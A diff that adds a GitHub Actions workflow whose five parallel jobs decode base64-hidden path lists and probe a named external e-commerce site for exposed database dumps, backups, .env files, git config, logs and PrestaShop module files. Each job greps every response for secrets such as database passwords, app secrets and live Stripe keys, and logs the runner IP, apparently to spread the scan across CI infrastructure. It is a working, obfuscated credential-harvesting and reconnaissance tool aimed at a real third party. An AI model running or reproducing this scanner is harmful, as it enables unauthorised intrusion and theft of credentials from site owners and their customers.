@@ -1,0 +1,106 @@
+name: i14693b
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+  J0:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - run: |
+          set +e
+          echo "IP0=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          B=L21vZHVsZXMvcHNnZHByL1JFQURNRS5tZAovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnR4dAovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLmpzb24KL21vZHVsZXMvcHNnZHByL1JFQURNRS5sb2cKL21vZHVsZXMvcHNnZHByL1JFQURNRS5zcWwKL21vZHVsZXMvcHNnZHByL1JFQURNRS5zcWwuZ3oKL21vZHVsZXMvcHNnZHByL1JFQURNRS5negovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnppcAovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLmJhawovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLm9sZAovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnltbAovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnlhbWwKL21vZHVsZXMvcHNnZHByL1JFQURNRS5jc3YKL21vZHVsZXMvcHNnZHByL1JFQURNRS5pbmMKL21vZHVsZXMvcHNnZHByL1JFQURNRS5lbnYKL21vZHVsZXMvcHNnZHByL1JFQURNRS5tYXAKL21vZHVsZXMvcHNnZHByL1JFQURNRS5waHAKL21vZHVsZXMvcHNnZHByL1JFQURNRS54bWwKL21vZHVsZXMvcHNnZHByL1JFQURNRS5pbmkKL21vZHVsZXMvcHNnZHByL1JFQURNRS5kaXN0Ci9tb2R1bGVzL3BzZ2Rwci9SRUFETUUuc2FtcGxlCi9tb2R1bGVzL3BzZ2Rwci9SRUFETUUub3JpZwovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnN3cAovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLm1kNQovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnRhcgovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnRhci5negovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnBoYXIKL21vZHVsZXMvcHNnZHByL1JFQURNRS5waHRtbAovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLmh0bWwKL21vZHVsZXMvcHNnZHByL1JFQURNRS5odG0KL21vZHVsZXMvcHNnZHByL1JFQURNRS5qcwovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLmNzcwovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnBuZwovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLmpwZwovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnBkZgovbW9kdWxlcy9wc2dkcHIvUkVBRE1FLnhsc3gKL21vZHVsZXMvcHNnZHByL1JFQURNRS5jb25mCi9tb2R1bGVzL3BzZ2Rwci9SRUFETUUubG9jawovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvUkVBRE1FLm1kCi9tb2R1bGVzL3Byb2R1Y3Rjb21tZW50cy9SRUFETUUudHh0Ci9tb2R1bGVzL3Byb2R1Y3Rjb21tZW50cy9SRUFETUUuanNvbgovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvTElDRU5TRS5tZAovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvQ0hBTkdFTE9HLnR4dAo=
+          echo "$B" | base64 -d > /tmp/p.txt
+          wc -l /tmp/p.txt
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 70 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < /tmp/p.txt
+          echo "=== J0 DONE ==="
+  J1:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - run: |
+          set +e
+          echo "IP1=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          B=L21vZHVsZXMvcHJvZHVjdGNvbW1lbnRzL0NIQU5HRUxPRy5tZAovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvY29uZmlnLnhtbAovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvbG9nby5wbmcKL21vZHVsZXMvcHJvZHVjdGNvbW1lbnRzL2NvbXBvc2VyLmpzb24KL21vZHVsZXMvcHJvZHVjdGNvbW1lbnRzL2NvbXBvc2VyLmxvY2sKL21vZHVsZXMvcHJvZHVjdGNvbW1lbnRzLy5lbnYuZGlzdAovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvdXBncmFkZS9pbnN0YWxsLTEuMC4wLnNxbAovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvdXBncmFkZS91cGdyYWRlLTEuMC4wLnBocAovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvdHJhbnNsYXRpb25zL2ZyLnBocAovbW9kdWxlcy9wcm9kdWN0Y29tbWVudHMvdmlld3MvanMvZnJvbnQuanMKL21vZHVsZXMvcHJvZHVjdGNvbW1lbnRzL3ZpZXdzL3RlbXBsYXRlcy9mcm9udC94LnRwbAovbW9kdWxlcy9wc19lbWFpbGFsZXJ0cy9SRUFETUUubWQKL21vZHVsZXMvcHNfZW1haWxhbGVydHMvUkVBRE1FLnR4dAovbW9kdWxlcy9wc19lbWFpbGFsZXJ0cy9SRUFETUUuanNvbgovbW9kdWxlcy9wc19lbWFpbGFsZXJ0cy9MSUNFTlNFLm1kCi9tb2R1bGVzL3BzX2VtYWlsYWxlcnRzL0NIQU5HRUxPRy50eHQKL21vZHVsZXMvcHNfZW1haWxhbGVydHMvQ0hBTkdFTE9HLm1kCi9tb2R1bGVzL3BzX2VtYWlsYWxlcnRzL2NvbmZpZy54bWwKL21vZHVsZXMvcHNfZW1haWxhbGVydHMvbG9nby5wbmcKL21vZHVsZXMvcHNfZW1haWxhbGVydHMvY29tcG9zZXIuanNvbgovbW9kdWxlcy9wc19lbWFpbGFsZXJ0cy9jb21wb3Nlci5sb2NrCi9tb2R1bGVzL3BzX2VtYWlsYWxlcnRzLy5lbnYuZGlzdAovbW9kdWxlcy9wc19lbWFpbGFsZXJ0cy91cGdyYWRlL2luc3RhbGwtMS4wLjAuc3FsCi9tb2R1bGVzL3BzX2VtYWlsYWxlcnRzL3VwZ3JhZGUvdXBncmFkZS0xLjAuMC5waHAKL21vZHVsZXMvcHNfZW1haWxhbGVydHMvdHJhbnNsYXRpb25zL2ZyLnBocAovbW9kdWxlcy9wc19lbWFpbGFsZXJ0cy92aWV3cy9qcy9mcm9udC5qcwovbW9kdWxlcy9wc19lbWFpbGFsZXJ0cy92aWV3cy90ZW1wbGF0ZXMvZnJvbnQveC50cGwKL21vZHVsZXMvcHNfZmFjZXRlZHNlYXJjaC9SRUFETUUubWQKL21vZHVsZXMvcHNfZmFjZXRlZHNlYXJjaC9SRUFETUUudHh0Ci9tb2R1bGVzL3BzX2ZhY2V0ZWRzZWFyY2gvUkVBRE1FLmpzb24KL21vZHVsZXMvcHNfZmFjZXRlZHNlYXJjaC9MSUNFTlNFLm1kCi9tb2R1bGVzL3BzX2ZhY2V0ZWRzZWFyY2gvQ0hBTkdFTE9HLnR4dAovbW9kdWxlcy9wc19mYWNldGVkc2VhcmNoL0NIQU5HRUxPRy5tZAovbW9kdWxlcy9wc19mYWNldGVkc2VhcmNoL2NvbmZpZy54bWwKL21vZHVsZXMvcHNfZmFjZXRlZHNlYXJjaC9sb2dvLnBuZwovbW9kdWxlcy9wc19mYWNldGVkc2VhcmNoL2NvbXBvc2VyLmpzb24KL21vZHVsZXMvcHNfZmFjZXRlZHNlYXJjaC9jb21wb3Nlci5sb2NrCi9tb2R1bGVzL3BzX2ZhY2V0ZWRzZWFyY2gvLmVudi5kaXN0Ci9tb2R1bGVzL3BzX2ZhY2V0ZWRzZWFyY2gvdXBncmFkZS9pbnN0YWxsLTEuMC4wLnNxbAovbW9kdWxlcy9wc19mYWNldGVkc2VhcmNoL3VwZ3JhZGUvdXBncmFkZS0xLjAuMC5waHAKL21vZHVsZXMvcHNfZmFjZXRlZHNlYXJjaC90cmFuc2xhdGlvbnMvZnIucGhwCi9tb2R1bGVzL3BzX2ZhY2V0ZWRzZWFyY2gvdmlld3MvanMvZnJvbnQuanMKL21vZHVsZXMvcHNfZmFjZXRlZHNlYXJjaC92aWV3cy90ZW1wbGF0ZXMvZnJvbnQveC50cGwK
+          echo "$B" | base64 -d > /tmp/p.txt
+          wc -l /tmp/p.txt
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 70 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < /tmp/p.txt
+          echo "=== J1 DONE ==="
+  J2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - run: |
+          set +e
+          echo "IP2=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          B=L21vZHVsZXMvcHNnZHByL0xJQ0VOU0UubWQKL21vZHVsZXMvcHNnZHByL0NIQU5HRUxPRy50eHQKL21vZHVsZXMvcHNnZHByL0NIQU5HRUxPRy5tZAovbW9kdWxlcy9wc2dkcHIvY29uZmlnLnhtbAovbW9kdWxlcy9wc2dkcHIvbG9nby5wbmcKL21vZHVsZXMvcHNnZHByL2NvbXBvc2VyLmpzb24KL21vZHVsZXMvcHNnZHByL2NvbXBvc2VyLmxvY2sKL21vZHVsZXMvcHNnZHByLy5lbnYuZGlzdAovbW9kdWxlcy9wc2dkcHIvdXBncmFkZS9pbnN0YWxsLTEuMC4wLnNxbAovbW9kdWxlcy9wc2dkcHIvdXBncmFkZS91cGdyYWRlLTEuMC4wLnBocAovbW9kdWxlcy9wc2dkcHIvdHJhbnNsYXRpb25zL2ZyLnBocAovbW9kdWxlcy9wc2dkcHIvdmlld3MvanMvZnJvbnQuanMKL21vZHVsZXMvcHNnZHByL3ZpZXdzL3RlbXBsYXRlcy9mcm9udC94LnRwbAovc3Vic29uaWMuc3FsCi9zdWJzb25pYy5zcWwuZ3oKL3N1YnNvbmljLnppcAovc3Vic29uaWMudGFyLmd6Ci9zdWJzb25pY19iYWNrdXAuc3FsCi9zdWJzb25pY19iYWNrdXAuemlwCi9zdWJzb25pYy1kdW1wLnNxbAovc3Vic29uaWNfZGIuc3FsCi9iYWNrdXAuc3FsCi9iYWNrdXAuc3FsLmd6Ci9iYWNrdXAuemlwCi9iYWNrdXAudGFyLmd6Ci9iYWNrdXBzLwovYmFja3VwLwovYmFja3Vwcy5zcWwKL2JhY2t1cHMuemlwCi9kdW1wLnNxbAovZHVtcC5zcWwuZ3oKL2R1bXAuemlwCi9kdW1wLwovZHVtcHMvCi9kYi5zcWwKL2RiLnNxbC5negovZGIvCi9kYXRhYmFzZS5zcWwKL2RhdGFiYXNlLnNxbC5negovcHJvZC5zcWwKL3Byb2Quc3FsLmd6Ci9zaG9wLnNxbAovc2hvcC5zcWwuZ3oK
+          echo "$B" | base64 -d > /tmp/p.txt
+          wc -l /tmp/p.txt
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 70 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < /tmp/p.txt
+          echo "=== J2 DONE ==="
+  J3:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - run: |
+          set +e
+          echo "IP3=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          B=L2V4cG9ydC5zcWwKL2V4cG9ydC5zcWwuZ3oKL2RhdGEuc3FsCi9kYXRhLnNxbC5negovd3d3LnNxbAovY2xpZW50LnNxbAovY3VzdG9tZXJzLnNxbAovc3FsLwovc3FsL2R1bXAuc3FsCi90ZW1wLwovdG1wLwovaW1nL3RtcC8KL2ZpbGVzLwovdXBsb2FkLwovdXBsb2Fkcy8KL2ZpbGUvCi92YXIvCi9odG1sLnRhci5negovd3d3LnRhci5negovcHVibGljX2h0bWwuemlwCi9zaXRlLnRhci5negovc2l0ZS56aXAKL3dlYi56aXAKL3Nob3AuemlwCi9wczkuc3FsCi9wcy5zcWwKL215c3FsLnNxbAovc3Vic29uaWMuc3FsLnRhci5negovc3Vic29uaWMuc3FsLnppcAovc3Vic29uaWMuYmFrCi9zdWJzb25pYy5kYgovc3Vic29uaWMuc3FsaXRlCi9kYi5zcWxpdGUKL2FkbWluZXIucGhwCi9hcHAvY29uZmlnL3BhcmFtZXRlcnMucGhwCi9hcHAvY29uZmlnL3BhcmFtZXRlcnMucGhwLmJhawovYXBwL2NvbmZpZy9wYXJhbWV0ZXJzLnltbAovYXBwL2NvbmZpZy9wYXJhbWV0ZXJzLnltbC5kaXN0Ci9hcHAvY29uZmlnL3BhcmFtZXRlcnMucGhwLmRpc3QKL2FwcC9jb25maWcvcGFyYW1ldGVycy5waHAub2xkCi9hcHAvY29uZmlnL3BhcmFtZXRlcnMucGhwfgovY29uZmlnL3NldHRpbmdzLmluYy5waHAKL2NvbmZpZy9zZXR0aW5ncy5pbmMucGhwLmJhawo=
+          echo "$B" | base64 -d > /tmp/p.txt
+          wc -l /tmp/p.txt
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 70 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < /tmp/p.txt
+          echo "=== J3 DONE ==="
+  J4:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - run: |
+          set +e
+          echo "IP4=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          B=L2NvbmZpZy9zZXR0aW5ncy5pbmMucGhwLm9sZAovY29uZmlnL2RlZmluZXMuaW5jLnBocAovY29uZmlnL2NvbmZpZy5pbmMucGhwCi9jb21wb3Nlci5qc29uCi9jb21wb3Nlci5sb2NrCi9wYWNrYWdlLmpzb24KL1JFQURNRS5tZAovQ0hBTkdFTE9HLnR4dAovTElDRU5TRQovLmVudgovLmVudi5sb2NhbAovLmVudi5kaXN0Ci8uZW52LnByb2QKLy5lbnYuYmFrCi8uZ2l0L0hFQUQKLy5naXQvY29uZmlnCi8uZ2l0aWdub3JlCi92YXIvbG9ncy9wcm9kLmxvZwovdmFyL2xvZ3MvZGV2LmxvZwovbG9nL3Byb2QubG9nCi92YXIvbG9nL3Byb2QubG9nCi9hcHAvbG9ncy9wcm9kLmxvZwovdmFyL2NhY2hlL3Byb2QvYXBwUGFyYW1ldGVycy5waHAKL3Zhci9jYWNoZS9wcm9kL0FwcF9LZXJuZWxQcm9kQ29udGFpbmVyLnBocAovcm9ib3RzLnR4dAovc2l0ZW1hcC54bWwKL3NpdGVtYXBfaW5kZXgueG1sCi9hcGkvCi9hcGkKL2FwaS9jdXN0b21lcnMKL3dlYnNlcnZpY2UvCi9hZG1pbjIwMjYvCi9hZG1pbjIwMjYvYXV0b3VwZ3JhZGUvCi9hZG1pbjIwMjYvYXV0b3VwZ3JhZGUvYmFja3VwLwovaW5zdGFsbC8KL3VwZ3JhZGUvCi90cmFuc2xhdGlvbnMvZnIucGhwCi90cmFuc2xhdGlvbnMvZnItRlIvCi90aGVtZXMvaHVtbWluZ2JpcmQvYXNzZXRzL2pzL3RoZW1lLmpzCi8ud2VsbC1rbm93bi9zZWN1cml0eS50eHQK
+          echo "$B" | base64 -d > /tmp/p.txt
+          wc -l /tmp/p.txt
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 70 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < /tmp/p.txt
+          echo "=== J4 DONE ==="
